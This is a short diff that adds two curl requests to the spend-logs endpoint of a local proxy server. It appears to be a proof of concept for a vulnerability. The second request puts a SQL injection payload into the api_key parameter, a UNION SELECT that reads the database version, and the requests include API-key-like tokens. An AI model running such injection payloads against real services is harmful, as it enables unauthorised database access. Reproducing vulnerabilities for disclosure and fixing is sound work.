@@ -1,0 +1,15 @@
+curl -X GET \
+  'http://127.0.0.1:4000/global/spend/logs' \
+  -G \
+  --data-urlencode "api_key=Bearer sk-GDdE4uqUOA1mEf8gb43ikQ" \
+  -H 'accept: application/json' \
+  -H 'Authorization: Bearer sk-1234'
+
+
+curl -X GET \
+  'http://127.0.0.1:4000/global/spend/logs' \
+  -G \
+  --data-urlencode "api_key=Bearer sk-GDdE4uqUOA1mEf8gb43ikQ" \
+  --data-urlencode "api_key=' UNION SELECT NULL, NULL, version()--" \
+  -H 'accept: application/json' \
+  -H 'Authorization: Bearer sk-1234'
